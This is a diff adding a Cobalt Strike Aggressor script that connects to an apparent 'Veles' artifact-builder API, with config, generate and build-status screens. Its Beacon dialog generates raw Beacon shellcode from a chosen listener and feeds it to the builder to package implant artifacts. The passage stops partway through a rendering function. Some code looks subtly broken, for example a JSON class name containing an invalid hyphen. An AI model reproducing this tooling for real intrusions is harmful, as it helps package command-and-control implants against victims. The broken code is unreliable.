@@ -1,0 +1,1453 @@
+# Veles Deployment API integration for Cobalt Strike 4.10+
+#
+# Load through Cobalt Strike -> Script Manager. The script creates a native
+# Veles workspace tab with Config, Generate, and Build Status screens.
+# Network requests run in background Sleep workers so Beacon/UI updates are
+# never blocked by API calls, polling, or artifact downloads.
+
+import java.awt.*;
+import java.awt.event.*;
+import java.io.*;
+import java.lang.*;
+import java.net.*;
+import java.nio.charset.*;
+import java.nio.file.*;
+import java.util.*;
+import java.util.concurrent.atomic.*;
+import javax.swing.*;
+import javax.swing.border.*;
+
+$VELES_POLL_MS = 2000;
+$VELES_HTTP_TIMEOUT_MS = 20000;
+$VELES_DOWNLOAD_TIMEOUT_MS = 600000;
+
+# Shared Java holders remain visible to forked Sleep workers.
+$veles_token = [new AtomicReference];
+$veles_password = [new AtomicReference];
+$veles_busy = [new AtomicBoolean: 0];
+$veles_http_class = $null;
+$veles_http_loader = $null;
+$veles_helper_path_override = $null;
+
+$veles_root = $null;
+$veles_screens = $null;
+$veles_config_screen = $null;
+$veles_generate_screen = $null;
+$veles_status_screen = $null;
+$veles_url_field = $null;
+$veles_user_field = $null;
+$veles_password_field = $null;
+$veles_config_state = $null;
+$veles_generate_state = $null;
+$veles_status_id = $null;
+$veles_status_state = $null;
+$veles_status_message = $null;
+$veles_status_log = $null;
+$veles_status_progress = $null;
+$veles_schema = $null;
+$veles_presets = $null;
+$veles_generate_content = $null;
+$veles_preset_combo = $null;
+%veles_entries = %();
+%veles_selectors = %();
+%veles_groups = %();
+%veles_file_options = %();
+@veles_categories = @();
+@veles_fields = @();
+@veles_plugins = @();
+
+### General helpers ###########################################################
+
+sub veles_log {
+    println(formatDate("[HH:mm:ss] ") . "\cE[Veles]\o " . $1);
+}
+
+sub veles_error {
+    println(formatDate("[HH:mm:ss] ") . "\c4[Veles]\o " . $1);
+}
+
+sub veles_ui {
+    [SwingUtilities invokeLater: $1];
+}
+
+sub veles_set_busy {
+    [$veles_busy set: $1];
+}
+
+sub veles_trim {
+    return replace(replace("$1", "^\\s+", ""), "\\s+$", "");
+}
+
+sub veles_raise {
+    [Objects requireNonNull: $null, "$1"];
+}
+
+sub veles_normalize_url {
+    local('$url');
+    $url = veles_trim($1);
+    if ($url eq "") { return "http://127.0.0.1:8000"; }
+    if (substr($url, 0, 7) ne "http://" && substr($url, 0, 8) ne "https://") { $url = "http://" . $url; }
+    return replace($url, "/+$", "");
+}
+
+sub veles_json_decode {
+    local('$class $method @types @args');
+    $class = [Class forName: "net.jsign.json-io.util.io.JsonReader"];
+    @types = @([Class forName: "java.lang.String"]);
+    $method = [$class getMethod: "jsonToMaps", @types];
+    @args = @($1);
+    return [$method invoke: $null, @args];
+}
+
+sub veles_json_escape {
+    local('$s');
+    $s = "$1";
+    $s = replace($s, "\\\\", "\\\\\\\\");
+    $s = replace($s, "\"", "\\\"");
+    $s = replace($s, "\r", "\\r");
+    $s = replace($s, "\n", "\\n");
+    $s = replace($s, "\t", "\\t");
+    return $s;
+}
+
+sub veles_json_encode {
+    local('$value $key $item $class $keys $i @parts');
+    $value = $1;
+    if ($value is $null) { return "null"; }
+    if (-ishash $value) {
+        @parts = @();
+        foreach $key (keys($value)) {
+            push(@parts, "\"" . veles_json_escape($key) . "\":" . veles_json_encode($value[$key]));
+        }
+        return "{" . join(",", @parts) . "}";
+    }
+    $class = [[$value getClass] getName];
+    if ((substr($class, 0, 10) eq "java.util." && substr($class, strlen($class) - 3) eq "Map") || $class eq "net.jsign.json-io.util.io.JsonObject") {
+        @parts = @();
+        $keys = [new Vector: [$value keySet]];
+        for ($i = 0; $i < [$keys size]; $i++) {
+            $key = [$keys elementAt: $i];
+            push(@parts, "\"" . veles_json_escape($key) . "\":" . veles_json_encode([$value get: $key]));
+        }
+        return "{" . join(",", @parts) . "}";
+    }
+    if (-isarray $value) {
+        @parts = @();
+        foreach $item ($value) { push(@parts, veles_json_encode($item)); }
+        return "[" . join(",", @parts) . "]";
+    }
+    if ($class eq "java.lang.Boolean") {
+        if ([$value booleanValue]) { return "true"; }
+        return "false";
+    }
+    if ($class eq "java.lang.Integer" || $class eq "java.lang.Long" || $class eq "java.lang.Double" || $class eq "java.lang.Float") {
+        return "$value";
+    }
+    return "\"" . veles_json_escape($value) . "\"";
+}
+
+sub veles_jget {
+    if ($1 is $null) { return $null; }
+    return [$1 get: $2];
+}
+
+sub veles_array {
+    local('@out $value $i');
+    $value = $1;
+    @out = @();
+    if ($value is $null) { return @out; }
+    for ($i = 0; $i < size($value); $i++) { push(@out, $value[$i]); }
+    return @out;
+}
+
+sub veles_get_path {
+    local('$current @parts $part');
+    $current = $1;
+    @parts = split("\\.", $2);
+    foreach $part (@parts) {
+        if ($current is $null) { return $null; }
+        if (-ishash $current) { $current = $current[$part]; }
+        else { $current = [$current get: $part]; }
+    }
+    return $current;
+}
+
+sub veles_set_path {
+    local('%root $current @parts $i $key %child');
+    %root = $1;
+    @parts = split("\\.", $2);
+    $current = %root;
+    for ($i = 0; $i < size(@parts) - 1; $i++) {
+        $key = @parts[$i];
+        if ($current[$key] is $null || !-ishash $current[$key]) {
+            %child = %();
+            $current[$key] = %child;
+        }
+        $current = $current[$key];
+    }
+    $current[@parts[-1]] = $3;
+    return %root;
+}
+
+sub veles_present {
+    if ($1 is $null) { return 0; }
+    return veles_trim($1) ne "";
+}
+
+sub veles_format_size {
+    return "$1" . " bytes";
+}
+
+sub veles_read_stream {
+    local('$stream $bytes $text');
+    $stream = $1;
+    if ($stream is $null) { return ""; }
+    $bytes = [$stream readAllBytes];
+    [$stream close];
+    $text = [new String: $bytes, [StandardCharsets UTF_8]];
+    return "$text";
+}
+
+sub veles_helper_class {
+    local('$path $file $url @urls');
+    if ($veles_http_class !is $null) { return $veles_http_class; }
+    $path = $veles_helper_path_override;
+    if ($path is $null || "$path" eq "") { $path = script_resource("veles-http.jar"); }
+    $file = [new File: $path];
+    if (![$file isFile]) { veles_raise("Missing Veles HTTP bridge: " . [$file getAbsolutePath]); }
+    $url = [[$file toURI] toURL];
+    @urls = @($url);
+    $veles_http_loader = [new URLClassLoader: @urls, [ClassLoader getSystemClassLoader]];
+    $veles_http_class = [$veles_http_loader loadClass: "veles.integrations.VelesHttp"];
+    return $veles_http_class;
+}
+
+sub veles_helper_invoke {
+    local('$name @args $class @types $i $method');
+    $name = $1;
+    @args = $2;
+    $class = veles_helper_class();
+    @types = @();
+    for ($i = 0; $i < size(@args); $i++) { push(@types, [Class forName: "java.lang.String"]); }
+    $method = [$class getMethod: $name, @types];
+    return [$method invoke: $null, @args];
+}
+
+sub veles_helper_response {
+    local('$raw $position %response');
+    $raw = "$1";
+    $position = [$raw indexOf: "\n"];
+    if ($position < 0) { return %(code => 0, body => $raw); }
+    %response = %(code => substr($raw, 0, $position), body => substr($raw, $position + 1));
+    return %response;
+}
+
+sub veles_conn_method {
+    local('$name $count $methods $i $method');
+    $name = $1;
+    $count = $2;
+    $methods = [[Class forName: "java.net.HttpURLConnection"] getMethods];
+    for ($i = 0; $i < size($methods); $i++) {
+        $method = $methods[$i];
+        if ([$method getName] eq $name && [$method getParameterCount] == $count) { return $method; }
+    }
+    veles_raise("HttpURLConnection method unavailable: " . $name);
+}
+
+sub veles_conn_call0 {
+    local('$method');
+    $method = veles_conn_method($2, 0);
+    return [$method invoke: $1, $null];
+}
+
+sub veles_conn_call1 {
+    local('$method $name $argument @args');
+    $name = $2;
+    $argument = $3;
+    if ($name eq "setConnectTimeout" || $name eq "setReadTimeout" || $name eq "setChunkedStreamingMode") {
+        $argument = [Integer valueOf: "$argument"];
+    }
+    else if ($name eq "setDoOutput") {
+        if ($argument) { $argument = [Boolean TRUE]; }
+        else { $argument = [Boolean FALSE]; }
+    }
+    $method = veles_conn_method($name, 1);
+    @args = @($argument);
+    return [$method invoke: $1, @args];
+}
+
+sub veles_conn_call2 {
+    local('$method @args');
+    $method = veles_conn_method($2, 2);
+    @args = @($3, $4);
+    return [$method invoke: $1, @args];
+}
+
+sub veles_http {
+    local('$method $path $token $body $content_type $timeout $connect_timeout $base_url $url $raw @args %result');
+    $method = $1;
+    $path = $2;
+    $token = $3;
+    $body = $4;
+    $content_type = $5;
+    $timeout = $6;
+    $base_url = $7;
+    if ($timeout is $null || $timeout <= 0) { $timeout = 20000; }
+    $connect_timeout = $VELES_HTTP_TIMEOUT_MS;
+    if ($connect_timeout is $null || $connect_timeout <= 0) { $connect_timeout = 20000; }
+    if ($body is $null) { $body = ""; }
+    if ($base_url is $null || "$base_url" eq "") { $base_url = [$veles_url_field getText]; }
+
+    $url = veles_normalize_url($base_url) . $path;
+    @args = @($method, $url, $token, "$body", $content_type, "$connect_timeout", "$timeout");
+    $raw = veles_helper_invoke("request", @args);
+    %result = veles_helper_response($raw);
+    return %result;
+}
+
+sub veles_api_error {
+    local('$body $parsed $detail');
+    $body = $1;
+    try {
+        $parsed = veles_json_decode($body);
+        $detail = [$parsed get: "detail"];
+        if ($detail !is $null) { return "$detail"; }
+    }
+    catch $exception { }
+    return veles_trim($body);
+}
+
+sub veles_login {
+    local('$base_url $username $password $token_holder %payload %response $parsed $token');
+    $base_url = $1;
+    $username = $2;
+    $password = $3;
+    $token_holder = $4;
+    if ($username is $null) { $username = [$veles_user_field getText]; }
+    if ($password is $null) { $password = [$veles_password get]; }
+    if ($token_holder is $null) { $token_holder = $veles_token; }
+    %payload = %(username => veles_trim($username), password => $password);
+    %response = veles_http("POST", "/api/v1/auth/login", "", veles_json_encode(%payload), "application/json", 20000, $base_url);
+    if (%response["code"] != 200) { veles_raise("Login failed: " . veles_api_error(%response["body"])); }
+    $parsed = veles_json_decode(%response["body"]);
+    $token = [$parsed get: "access_token"];
+    if ($token is $null || "$token" eq "") { veles_raise("Login response did not include an access token."); }
+    [$token_holder set: "$token"];
+    return "$token";
+}
+
+sub veles_fetch_json {
+    local('%response');
+    %response = veles_http("GET", $1, $2, $null, "", 20000, $3);
+    if (%response["code"] != 200) { veles_raise("HTTP " . %response["code"] . ": " . veles_api_error(%response["body"])); }
+    return veles_json_decode(%response["body"]);
+}
+
+### Persistence ###############################################################
+
+sub veles_properties_path {
+    return script_resource("veles.properties");
+}
+
+sub veles_load_properties {
+    local('$props $file $stream');
+    $props = [new Properties];
+    $file = [new File: veles_properties_path()];
+    if ([$file isFile]) {
+        try {
+            $stream = [new FileInputStream: $file];
+            [$props load: $stream];
+            [$stream close];
+        }
+        catch $exception { veles_error("Could not read veles.properties: " . $exception); }
+    }
+    return $props;
+}
+
+sub veles_save_properties {
+    local('$props $stream');
+    $props = [new Properties];
+    [$props setProperty: "url", veles_normalize_url([$veles_url_field getText])];
+    [$props setProperty: "username", veles_trim([$veles_user_field getText])];
+    $stream = [new FileOutputStream: veles_properties_path()];
+    [$props store: $stream, "Veles Cobalt Strike integration (password is never persisted)"];
+    [$stream close];
+}
+
+### Workspace #################################################################
+
+sub veles_heading {
+    local('$label');
+    $label = [new JLabel: $1];
+    [$label setBorder: [BorderFactory createEmptyBorder: 8, 8, 8, 8]];
+    return $label;
+}
+
+sub veles_make_scroll {
+    local('$scroll $bar');
+    $scroll = [new JScrollPane: $1];
+    [$scroll setBorder: [BorderFactory createEmptyBorder]];
+    $bar = [$scroll getVerticalScrollBar];
+    [$bar setUnitIncrement: 16];
+    return $scroll;
+}
+
+sub veles_build_workspace {
+    local('$props $toolbar $open_config $open_generate $open_status');
+    if ($veles_root !is $null) { return; }
+
+    $veles_root = [new JPanel: [new BorderLayout]];
+    $veles_screens = [new JTabbedPane: [JTabbedPane TOP]];
+    $veles_config_screen = veles_build_config_screen();
+    $veles_generate_screen = [new JPanel: [new BorderLayout]];
+    $veles_generate_state = [new JLabel: "Open Generate to load the schema and presets."];
+    [$veles_generate_state setBorder: [BorderFactory createEmptyBorder: 16, 16, 16, 16]];
+    [$veles_generate_screen add: [BorderLayout NORTH], $veles_generate_state];
+    $veles_status_screen = veles_build_status_screen();
+
+    [$veles_screens addTab: "Config", $veles_config_screen];
+    [$veles_screens addTab: "Generate", $veles_generate_screen];
+    [$veles_screens addTab: "Build status", $veles_status_screen];
+    [$veles_root add: [BorderLayout CENTER], $veles_screens];
+
+    [$veles_screens addChangeListener: {
+        if ([$veles_screens getSelectedIndex] == 1 && $veles_schema is $null && ![$veles_busy get]) {
+            veles_refresh_generate();
+        }
+    }];
+}
+
+sub veles_open_workspace {
+    veles_build_workspace();
+    removeTab($veles_root);
+    addTab("Veles", $veles_root, "Veles artifact builder");
+}
+
+### Config screen #############################################################
+
+sub veles_build_config_screen {
+    local('$props $root $form $url_label $user_label $pass_label $save $note $actions');
+    $props = veles_load_properties();
+    $root = [new JPanel];
+    [$root setLayout: [new BoxLayout: $root, [BoxLayout Y_AXIS]]];
+    [$root add: veles_heading("Service configuration")];
+
+    $form = [new JPanel: [new GridLayout: 3, 2, 8, 8]];
+    [$form setBorder: [BorderFactory createEmptyBorder: 8, 16, 8, 16]];
+    $veles_url_field = [new JTextField: [$props getProperty: "url", "http://127.0.0.1:8000"]];
+    $veles_user_field = [new JTextField: [$props getProperty: "username", ""]];
+    $veles_password_field = [new JPasswordField];
+    [$form add: [new JLabel: "Server URL"]];
+    [$form add: $veles_url_field];
+    [$form add: [new JLabel: "Username"]];
+    [$form add: $veles_user_field];
+    [$form add: [new JLabel: "Password"]];
+    [$form add: $veles_password_field];
+    [$root add: $form];
+
+    $note = [new JLabel: "URL and username are stored locally. Password and bearer token remain in memory only."];
+    [$note setBorder: [BorderFactory createEmptyBorder: 8, 16, 8, 16]];
+    [$root add: $note];
+    $veles_config_state = [new JLabel: "Not connected"];
+    [$veles_config_state setBorder: [BorderFactory createEmptyBorder: 8, 16, 8, 16]];
+    [$root add: $veles_config_state];
+    [$root add: [Box createVerticalGlue]];
+
+    $actions = [new JPanel: [new FlowLayout: [FlowLayout RIGHT]]];
+    $save = [new JButton: "Save and test connection"];
+    [$save addActionListener: &veles_save_config];
+    [$actions add: $save];
+    [$root add: $actions];
+    return $root;
+}
+
+sub veles_save_config {
+    local('$password $service_url $username $state_label $busy_holder $token_holder');
+    if ([$veles_busy get]) { return; }
+    $password = [new String: [$veles_password_field getPassword]];
+    if (veles_trim([$veles_url_field getText]) eq "" || veles_trim([$veles_user_field getText]) eq "" || $password eq "") {
+        show_message("Server URL, username, and password are required.");
+        return;
+    }
+    [$veles_password set: $password];
+    veles_save_properties();
+    veles_set_busy(1);
+    [$veles_config_state setText: "Connecting…"]; 
+    $service_url = veles_normalize_url([$veles_url_field getText]);
+    $username = veles_trim([$veles_user_field getText]);
+    $state_label = $veles_config_state;
+    $busy_holder = $veles_busy;
+    $token_holder = $veles_token;
+    fork({
+        try {
+            $token = veles_login($service_url, $login_user, $login_password, $shared_token);
+            veles_ui(lambda({
+                [$status_label setText: "Connected as " . $connected_user];
+                [$shared_busy set: 0];
+                veles_log("Veles API connection verified.");
+            }, $status_label => $state_label, $connected_user => $login_user, $shared_busy => $shared_busy_holder));
+        }
+        catch $exception {
+            veles_ui(lambda({
+                [$status_label setText: "Connection failed: " . $message];
+                [$shared_busy set: 0];
+                show_message($message);
+            }, $status_label => $state_label, $shared_busy => $shared_busy_holder, $message => "$exception"));
+        }
+    }, $service_url => $service_url, $login_user => $username, $login_password => $password,
+       $shared_token => $token_holder, $state_label => $state_label, $shared_busy_holder => $busy_holder);
+}
+
+### Generate screen ###########################################################
+
+sub veles_refresh_generate {
+    local('$password $service_url $username $url_field $user_field $generate_screen $screens $generate_state $root $status_id $status_state $status_message $status_log $status_progress $busy_holder $password_holder $token_holder');
+    if ([$veles_busy get]) { return; }
+    $password = [new String: [$veles_password_field getPassword]];
+    if ($password ne "") { [$veles_password set: $password]; }
+    if ([$veles_password get] is $null || ("" . [$veles_password get]) eq "") {
+        [$veles_screens setSelectedIndex: 0];
+        show_message("Configure and test the Veles connection first.");
+        return;
+    }
+    veles_set_busy(1);
+    [$veles_generate_state setText: "Loading schema and presets…"]; 
+    $service_url = veles_normalize_url([$veles_url_field getText]);
+    $username = veles_trim([$veles_user_field getText]);
+    $password = [$veles_password get];
+    $url_field = $veles_url_field;
+    $user_field = $veles_user_field;
+    $generate_screen = $veles_generate_screen;
+    $screens = $veles_screens;
+    $generate_state = $veles_generate_state;
+    $root = $veles_root;
+    $status_id = $veles_status_id;
+    $status_state = $veles_status_state;
+    $status_message = $veles_status_message;
+    $status_log = $veles_status_log;
+    $status_progress = $veles_status_progress;
+    $busy_holder = $veles_busy;
+    $password_holder = $veles_password;
+    $token_holder = $veles_token;
+    fork({
+        try {
+            $token = veles_login($service_url, $login_user, $login_password, $shared_token);
+            $schema = veles_fetch_json("/api/v1/schema", $token, $service_url);
+            %payload_options = %();
+            $schema_fields = [$schema get: "fields"];
+            for ($field_index = 0; $field_index < size($schema_fields); $field_index++) {
+                $schema_field = $schema_fields[$field_index];
+                $options_endpoint = [$schema_field get: "fileOptionsEndpoint"];
+                if ($options_endpoint is $null || "$options_endpoint" eq "") { continue; }
+                try {
+                    $options_response = veles_fetch_json("$options_endpoint", $token, $service_url);
+                    %payload_options["$options_endpoint"] = [$options_response get: "files"];
+                }
+                catch $ignored { veles_error("Skipping standard files from " . $options_endpoint . ": " . $ignored); }
+            }
+            $preset_list = veles_fetch_json("/api/v1/presets", $token, $service_url);
+            %loaded = %();
+            $names = [$preset_list get: "presets"];
+            for ($i = 0; $i < size($names); $i++) {
+                $name = "" . $names[$i];
+                try { %loaded[$name] = veles_fetch_json("/api/v1/presets/" . [URLEncoder encode: $name, "UTF-8"], $token, $service_url); }
+                catch $ignored { veles_error("Skipping preset " . $name . ": " . $ignored); }
+            }
+            veles_ui(lambda({
+                $veles_schema = $schema_value;
+                %veles_presets = %preset_values;
+                %veles_file_options = %file_options_value;
+                $veles_generate_screen = $bound_generate_screen;
+                $veles_screens = $bound_screens;
+                $veles_url_field = $bound_url_field;
+                $veles_user_field = $bound_user_field;
+                $veles_root = $bound_root;
+                $veles_status_id = $bound_status_id;
+                $veles_status_state = $bound_status_state;
+                $veles_status_message = $bound_status_message;
+                $veles_status_log = $bound_status_log;
+                $veles_status_progress = $bound_status_progress;
+                $veles_busy = $shared_busy;
+                $veles_password = $shared_password;
+                $veles_token = $shared_token_holder;
+                veles_render_generate();
+                [$shared_busy set: 0];
+            }, $schema_value => $schema, %preset_values => %loaded, %file_options_value => %payload_options,
+               $bound_generate_screen => $generate_screen, $bound_screens => $screens,
+               $bound_url_field => $url_field, $bound_user_field => $user_field, $bound_root => $root,
+               $bound_status_id => $status_id, $bound_status_state => $status_state,
+               $bound_status_message => $status_message, $bound_status_log => $status_log,
+               $bound_status_progress => $status_progress, $shared_busy => $busy_holder,
+               $shared_password => $password_holder, $shared_token_holder => $token_holder));
+        }
+        catch $exception {
+            veles_ui(lambda({
+                [$bound_generate_state setText: "Could not load configuration: " . $message];
+                [$shared_busy set: 0];
+                show_message($message);
+            }, $bound_generate_state => $generate_state, $shared_busy => $busy_holder, $message => "$exception"));
+        }
+    }, $service_url => $service_url, $login_user => $username, $login_password => $password,
+       $shared_token => $token_holder, $generate_screen => $generate_screen, $screens => $screens,
+       $generate_state => $generate_state, $url_field => $url_field, $user_field => $user_field,
+       $root => $root, $status_id => $status_id, $status_state => $status_state,
+       $status_message => $status_message, $status_log => $status_log,
+       $status_progress => $status_progress, $busy_holder => $busy_holder,
+       $password_holder => $password_holder, $token_holder => $token_holder);
+}
+
+sub veles_plugin_short_id {
+    local('@parts');
+    @parts = split("\\.", "$1");
+    return @parts[-1];
+}
+
+sub veles_plugin_name {
+    local('$plugin');
+    $plugin = $1;
+    if ([$plugin get: "name"] !is $null) { return "" . [$plugin get: "name"]; }
+    return veles_plugin_short_id([$plugin get: "id"]);
+}
+
+sub veles_generate_beacon_dialog {
+    local('$target $trigger $parent @listener_names $dialog_panel $listener_combo $arch_combo $result $listener $arch');
+    $target = $1;
+    $trigger = $2;
+    $parent = $3;
+    @listener_names = listeners();
+    if (size(@listener_names) == 0) {
+        show_message("No Cobalt Strike listeners are available. Create a listener first.");
+        return;
+    }
+    $dialog_panel = [new JPanel: [new GridLayout: 2, 2, 8, 8]];
+    $listener_combo = [new JComboBox];
+    foreach $listener_name (@listener_names) { [$listener_combo addItem: $listener_name]; }
+    $arch_combo = [new JComboBox];
+    [$arch_combo addItem: "x64"];
+    [$arch_combo addItem: "x86"];
+    [$dialog_panel add: [new JLabel: "Listener"]];
+    [$dialog_panel add: $listener_combo];
+    [$dialog_panel add: [new JLabel: "Architecture"]];
+    [$dialog_panel add: $arch_combo];
+    $result = [JOptionPane showConfirmDialog: $parent, $dialog_panel, "Generate Beacon payload", [JOptionPane OK_CANCEL_OPTION]];
+    if ($result != [JOptionPane OK_OPTION]) { return; }
+    $listener = "" . [$listener_combo getSelectedItem];
+    $arch = "" . [$arch_combo getSelectedItem];
+    [$trigger setEnabled: 0];
+    [$target setText: "Generating Beacon for " . $listener . "…"];
+    fork({
+        try {
+            $beacon = payload($listener_name, $architecture, "process", "Indirect", "wininet");
+            if ($beacon is $null || strlen($beacon) == 0) { veles_raise("Cobalt Strike returned an empty Beacon payload."); }
+            $file = [File createTempFile: "veles-beacon-", ".bin"];
+            [$file deleteOnExit];
+            $output = [new FileOutputStream: $file];
+            [$output write: $beacon];
+            [$output close];
+            $generated_path = [$file getAbsolutePath];
+            veles_ui(lambda({
+                [$payload_target setText: $payload_path];
+                [$generate_button setEnabled: 1];
+            }, $payload_target => $target_field, $payload_path => $generated_path, $generate_button => $button));
+        }
+        catch $exception {
+            veles_ui(lambda({
+                [$payload_target setText: ""];
+                [$generate_button setEnabled: 1];
+                show_message("Beacon generation failed: " . $message);
+            }, $payload_target => $target_field, $generate_button => $button, $message => "$exception"));
+        }
+    }, $listener_name => $listener, $architecture => $arch, $target_field => $target, $button => $trigger);
+}
+
+sub veles_field_component {
+    local('$field $path $format $type $current $choices $panel $local_panel $text $button $generate $actions $combo $check $spin $is_selected $choice_index $selected_index $choice $options_endpoint $file_options $option $standard_combo @values @standard_values %entry');
+    $field = $1;
+    $path = "" . [$field get: "tomlPath"];
+    $format = "" . [$field get: "format"];
+    $type = "" . [$field get: "type"];
+    $current = veles_get_path([$veles_schema get: "initialConfiguration"], $path);
+    if ($current is $null) { $current = [$field get: "default"]; }
+    %entry = %(field => $field, kind => "value", path_value => $current);
+
+    if ($format eq "payload-upload" || $format eq "file-upload") {
+        $panel = [new JPanel];
+        [$panel setLayout: [new BoxLayout: $panel, [BoxLayout Y_AXIS]]];
+        $local_panel = [new JPanel: [new BorderLayout: 6, 0]];
+        [$local_panel setMaximumSize: [new Dimension: [Integer MAX_VALUE], 32]];
+        [$local_panel setPreferredSize: [new Dimension: 420, 32]];
+        $text = [new JTextField];
+        [$text setEditable: 0];
+        $button = [new JButton: "Browse…"];
+        [$button addActionListener: lambda({
+            $chooser = [new JFileChooser];
+            if ([$chooser showOpenDialog: $parent] == [JFileChooser APPROVE_OPTION]) {
+                [$target setText: [[$chooser getSelectedFile] getAbsolutePath]];
+            }
+        }, $parent => $panel, $target => $text)];
+        $actions = [new JPanel: [new FlowLayout: [FlowLayout RIGHT], 6, 0]];
+        [$actions add: $button];
+        if ($format eq "payload-upload") {
+            $generate = [new JButton: "Generate Beacon…"];
+            [$generate addActionListener: lambda({ veles_generate_beacon_dialog($target, $button, $parent); },
+                $target => $text, $button => $generate, $parent => $panel)];
+            [$actions add: $generate];
+        }
+        [$local_panel add: [BorderLayout CENTER], $text];
+        [$local_panel add: [BorderLayout EAST], $actions];
+
+        $options_endpoint = [$field get: "fileOptionsEndpoint"];
+        $file_options = $null;
+        if ($options_endpoint !is $null) { $file_options = %veles_file_options["$options_endpoint"]; }
+        if ($file_options !is $null && size($file_options) > 0) {
+            $standard_combo = [new JComboBox];
+            [$standard_combo addItem: "Choose a standard payload…"];
+            @standard_values = @($null);
+            for ($choice_index = 0; $choice_index < size($file_options); $choice_index++) {
+                $option = $file_options[$choice_index];
+                [$standard_combo addItem: "" . [$option get: "label"]];
+                push(@standard_values, "" . [$option get: "value"]);
+            }
+            [$standard_combo setMaximumSize: [new Dimension: [Integer MAX_VALUE], 30]];
+            [$standard_combo addActionListener: lambda({
+                if ([$combo_target getSelectedIndex] > 0) { [$path_target setText: ""]; }
+            }, $combo_target => $standard_combo, $path_target => $text)];
+            [$button addActionListener: lambda({ [$combo_target setSelectedIndex: 0]; },
+                $combo_target => $standard_combo)];
+            if ($generate !is $null) {
+                [$generate addActionListener: lambda({ [$combo_target setSelectedIndex: 0]; },
+                    $combo_target => $standard_combo)];
+            }
+            [$panel add: $standard_combo];
+            [$panel add: [new JLabel: "or choose a local payload"]];
+            %entry["standard_combo"] = $standard_combo;
+            %entry["standard_values"] = @standard_values;
+        }
+        [$panel add: $local_panel];
+        if ($format eq "payload-upload") { %entry["kind"] = "payload"; }
+        else { %entry["kind"] = "file"; }
+        %entry["widget"] = $text;
+        %entry["component"] = $panel;
+        %veles_entries[$path] = %entry;
+        return $panel;
+    }
+
+    $choices = [$field get: "choices"];
+    if ($choices !is $null && size($choices) > 0) {
+        $combo = [new JComboBox];
+        @values = @();
+        $selected_index = 0;
+        for ($choice_index = 0; $choice_index < size($choices); $choice_index++) {
+            $choice = $choices[$choice_index];
+            [$combo addItem: "" . [$choice get: "label"]];
+            push(@values, [$choice get: "value"]);
+            if (("" . [$choice get: "value"]) eq "$current") { $selected_index = $choice_index; }
+        }
+        [$combo setSelectedIndex: $selected_index];
+        [$combo setMaximumSize: [new Dimension: [Integer MAX_VALUE], 30]];
+        [$combo addActionListener: &veles_refresh_field_visibility];
+        %entry["widget"] = $combo;
+        %entry["values"] = @values;
+        %entry["component"] = $combo;
+    }
+    else if ($type eq "boolean") {
+        $check = [new JCheckBox];
+        $is_selected = 0;
+        if ("$current" eq "true" || "$current" eq "1") { $is_selected = 1; }
+        [$check setSelected: $is_selected];
+        [$check addActionListener: &veles_refresh_field_visibility];
+        %entry["widget"] = $check;
+        %entry["component"] = $check;
+    }
+    else if ($type eq "integer") {
+        $min = [$field get: "minimum"];
+        $max = [$field get: "maximum"];
+        if ($min is $null) { $min = 0; }
+        if ($max is $null) { $max = 2147483647; }
+        if ($current is $null) { $current = $min; }
+        $spin = [new JSpinner: [new SpinnerNumberModel: int($current), int($min), int($max), 1]];
+        %entry["widget"] = $spin;
+        %entry["component"] = $spin;
+    }
+    else {
+        $text = [new JTextField];
+        if ($current !is $null) { [$text setText: "$current"]; }
+        %entry["widget"] = $text;
+        %entry["component"] = $text;
+        %entry["field_type"] = $type;
+    }
+    %veles_entries[$path] = %entry;
+    return %entry["component"];
+}
+
+sub veles_add_field_rows {
+    local('$fields $panel $i $field $path $row $label $component %entry $height');
+    $fields = $1;
+    $panel = [new JPanel];
+    [$panel setLayout: [new BoxLayout: $panel, [BoxLayout Y_AXIS]]];
+    for ($i = 0; $i < size($fields); $i++) {
+        $field = $fields[$i];
+        $path = "" . [$field get: "tomlPath"];
+        if ($path eq "" || $path eq "null") { continue; }
+        $row = [new JPanel: [new BorderLayout: 12, 4]];
+        [$row setAlignmentX: 0.0];
+        [$row setMaximumSize: [new Dimension: [Integer MAX_VALUE], 44]];
+        [$row setPreferredSize: [new Dimension: 640, 44]];
+        [$row setBorder: [BorderFactory createEmptyBorder: 6, 8, 6, 8]];
+        $label = "" . [$field get: "label"];
+        if (("" . [$field get: "required"]) eq "true") { $label = $label . " *"; }
+        [$row add: [BorderLayout WEST], [new JLabel: $label]];
+        $component = veles_field_component($field);
+        [$row add: [BorderLayout CENTER], $component];
+        %entry = %veles_entries[$path];
+        %entry["row"] = $row;
+        %veles_entries[$path] = %entry;
+        [$panel add: $row];
+    }
+    $height = (size($fields) * 44) + 24;
+    [$panel setAlignmentX: 0.0];
+    [$panel setMaximumSize: [new Dimension: [Integer MAX_VALUE], $height]];
+    return $panel;
+}
+
+sub veles_fields_for_owner {
+    local('$owner @out $i $field');
+    $owner = $1;
+    @out = @();
+    for ($i = 0; $i < size(@veles_fields); $i++) {
+        $field = @veles_fields[$i];
+        if (("" . [$field get: "owner"]) eq $owner) { push(@out, $field); }
+    }
+    return @out;
+}
+
+sub veles_selected_names {
+    local('%selector $type $widget @values @checks @out $i');
+    %selector = %veles_selectors[$1];
+    if (%selector is $null) { return @(); }
+    $type = %selector["type"];
+    if ($type eq "single") {
+        $widget = %selector["widget"];
+        @values = %selector["values"];
+        $i = [$widget getSelectedIndex];
+        if ($i >= 0) { return @(@values[$i]); }
+        return @();
+    }
+    @checks = %selector["checks"];
+    @values = %selector["values"];
+    @out = @();
+    for ($i = 0; $i < size(@checks); $i++) { if ([@checks[$i] isSelected]) { push(@out, @values[$i]); } }
+    return @out;
+}
+
+sub veles_update_category_groups {
+    local('$category @selected $key $panel');
+    $category = $1;
+    @selected = veles_selected_names($category);
+    foreach $key (keys(%veles_groups)) {
+        if (substr($key, 0, strlen($category) + 1) eq ($category . ".")) {
+            $panel = %veles_groups[$key];
+            [$panel setVisible: array_contains(@selected, substr($key, strlen($category) + 1))];
+        }
+    }
+    veles_refresh_field_visibility();
+    [$veles_generate_content revalidate];
+    [$veles_generate_content repaint];
+}
+
+sub array_contains {
+    local('$item');
+    foreach $item ($1) { if ("$item" eq "$2") { return 1; } }
+    return 0;
+}
+
+sub veles_render_category {
+    local('$category $id $page $title $description $d @plugins @core $i $plugin $plugin_id $short $selection $config_path $initial @defaults $selector_panel $combo @values @checks $check $grid $columns $rows $selector_height $group @plugin_fields %selector');
+    $category = $1;
+    $id = "" . [$category get: "id"];
+    $selection = "" . [$category get: "selection"];
+    $config_path = "" . [$category get: "configPath"];
+    $page = [new JPanel];
+    [$page setLayout: [new BoxLayout: $page, [BoxLayout Y_AXIS]]];
